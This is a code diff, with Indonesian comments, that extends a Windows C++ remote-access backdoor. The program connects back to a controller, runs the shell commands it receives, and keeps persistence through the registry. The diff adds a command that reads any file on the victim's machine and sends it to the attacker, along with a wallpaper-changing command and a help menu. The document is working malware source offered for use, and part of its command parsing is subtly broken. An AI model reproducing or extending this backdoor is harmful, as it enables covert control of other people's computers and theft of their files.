@@ -5,6 +5,7 @@
 #include <string>
 #include <vector>
 #include <sstream>
+#include <fstream>
 
 #pragma comment(lib, "ws2_32.lib")
 #pragma comment(lib, "wininet.lib")
@@ -28,8 +29,44 @@ void add_to_registry()
     }
 }
 
+// Fungsi untuk mengubah wallpaper
+std::string set_wallpaper(const std::string &imagePath)
+{
+    if (SystemParametersInfoA(SPI_SETDESKWALLPAPER, 0, (PVOID)imagePath.c_str(), SPIF_UPDATEINIFILE | SPIF_SENDCHANGE))
+    {
+        return "[INFO] Wallpaper berhasil diubah.";
+    }
+    return "[ERROR] Gagal mengubah wallpaper.";
+}
+
+// Fungsi untuk mengunduh file dari target ke attacker
+// Fungsi untuk mengunduh file dari target ke attacker
+std::string download_file(const std::string &filePath, SOCKET sock)
+{
+    std::ifstream file(filePath, std::ios::binary);
+    if (!file)
+    {
+        send(sock, "-1", 2, 0);
+        return "[ERROR] File tidak ditemukan.";
+    }
+
+    file.seekg(0, std::ios::end);
+    size_t fileSize = file.tellg();
+    file.seekg(0, std::ios::beg);
+
+    std::vector<char> buffer(fileSize);
+    file.read(buffer.data(), fileSize);
+    file.close();
+
+    std::string fileSizeStr = std::to_string(fileSize);
+    send(sock, fileSizeStr.c_str(), fileSizeStr.length(), 0); // Kirim ukuran file
+    Sleep(500);                                               // Tunggu sejenak agar ukuran file diterima dengan benar
+    send(sock, buffer.data(), buffer.size(), 0);              // Kirim file
+    return "[INFO] File dikirim ke attacker.";
+}
+
 // Fungsi menjalankan perintah shell
-std::string execCommand(const std::string &command)
+std::string execCommand(const std::string &command, SOCKET sock)
 {
     static std::string currentDir = "C:\\";
 
@@ -54,16 +91,31 @@ std::string execCommand(const std::string &command)
         return currentDir;
     }
 
-    // Perbaikan: Menangani perintah 'cls'
     if (command == "cls")
     {
-        return "\033[2J\033[H"; // Escape sequence untuk membersihkan layar pada terminal ANSI
+        return "\033[2J\033[H";
     }
 
-    std::string shellCommand = command;
+    if (command.substr(0, 12) == "set_wallpaper")
+    {
+        std::string imagePath = command.substr(13);
+        return set_wallpaper(imagePath);
+    }
+
+    if (command.substr(0, 8) == "download")
+    {
+        std::string filePath = command.substr(9);
+        return download_file(filePath, sock);
+    }
+
+    if (command == "help")
+    {
+        return "\n[HELP]\nCommands:\n - cd <path> : Navigate directories\n - cls : Clear screen\n - set_wallpaper <image> : Change wallpaper\n - download <file> : Download file from target\n - exit : Close session\n";
+    }
+
     char buffer[128];
     std::string result = "";
-    FILE *pipe = _popen(shellCommand.c_str(), "r");
+    FILE *pipe = _popen(command.c_str(), "r");
     if (!pipe)
         return "[ERROR] Failed to execute command.";
 
@@ -93,7 +145,6 @@ void run_backdoor()
         if (connect(sock, (struct sockaddr *)&server, sizeof(server)) == 0)
         {
             char buffer[1024];
-
             while (true)
             {
                 int recv_size = recv(sock, buffer, sizeof(buffer), 0);
@@ -102,7 +153,7 @@ void run_backdoor()
                 buffer[recv_size] = '\0';
                 std::string command(buffer);
 
-                std::string output = execCommand(command);
+                std::string output = execCommand(command, sock);
                 send(sock, output.c_str(), output.length(), 0);
             }
         }
